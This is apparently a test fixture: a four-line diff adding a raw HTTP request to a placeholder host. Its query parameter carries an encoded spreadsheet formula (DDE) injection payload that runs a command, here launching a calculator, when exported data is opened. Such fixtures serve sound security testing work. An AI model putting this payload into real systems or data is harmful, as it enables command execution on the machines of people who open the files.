@@ -1,0 +1,4 @@
+GET /a?q=%3DcMd|'%20/C%20cAlC'!a0 HTTP/1.1
+Host: demo.example.com
+Connection: close
+
